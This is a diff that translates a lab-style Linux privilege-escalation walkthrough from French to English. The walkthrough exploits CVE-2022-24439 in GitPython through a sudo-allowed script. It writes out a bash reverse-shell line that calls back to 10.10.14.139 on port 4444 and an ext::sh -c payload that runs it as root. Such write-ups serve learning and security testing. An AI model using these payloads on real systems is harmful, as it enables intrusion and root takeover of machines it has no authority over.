@@ -2,19 +2,19 @@
 icon: terminal
 ---
 
-# Sudo (GitPython) - Élévation de privilèges Linux
+# Sudo (GitPython) - Linux Privilege Escalation
 
-En exécutant la commande `sudo -l`, on découvre que nous avons la possibilité d'exécuter un script en tant que **root**.
+By running the `sudo -l` command, we discover that we can run a script as **root**.
 
 <figure><img src="../../.gitbook/assets/image (1470).png" alt=""><figcaption></figcaption></figure>
 
-Une version vulnérable de la bibliothèque Git, identifiée par la fonction `clone_from`, est présente. En affichant la liste des packages Python avec `pip3 list`, on remarque que **GitPython 3.1.29** est installé, une version connue pour la vulnérabilité **CVE-2022-24439**, qui permet l'exécution de code arbitraire. Cette faille peut être exploitée ainsi :
+A vulnerable version of the Git library, identified by the `clone_from` function, is present. By displaying the list of Python packages with `pip3 list`, we notice that **GitPython 3.1.29** is installed, a version known for vulnerability **CVE-2022-24439**, which allows arbitrary code execution. This flaw can be exploited as follows:
 
 <figure><img src="../../.gitbook/assets/image (1471).png" alt=""><figcaption></figcaption></figure>
 
 {% embed url="https://github.com/gitpython-developers/GitPython/issues/1515" %}
 
-Nous allons créer un script d'exploit dans le répertoire temporaire pour obtenir un reverse shell :
+We will create an exploit script in the temporary directory to get a shell reverse:
 
 ```bash
 bash -i >& /dev/tcp/10.10.14.139/4444 0>&1
@@ -22,11 +22,11 @@ bash -i >& /dev/tcp/10.10.14.139/4444 0>&1
 
 <div data-full-width="true"><figure><img src="../../.gitbook/assets/image (1475).png" alt=""><figcaption></figcaption></figure></div>
 
-Ensuite, sur notre machine, nous écoutons sur le port 4444 à l'aide de **netcat**
+Then, on our machine, we listen to port 4444 using **netcat**
 
 <figure><img src="../../.gitbook/assets/image (1474).png" alt="" width="502"><figcaption></figcaption></figure>
 
-Enfin, nous exécutons le binaire avec **sudo**, en y ajoutant notre payload:
+Finally, we run the binary with **sudo**, adding our payload:
 
 ```
 ext::sh -c bash% /tmp/shell
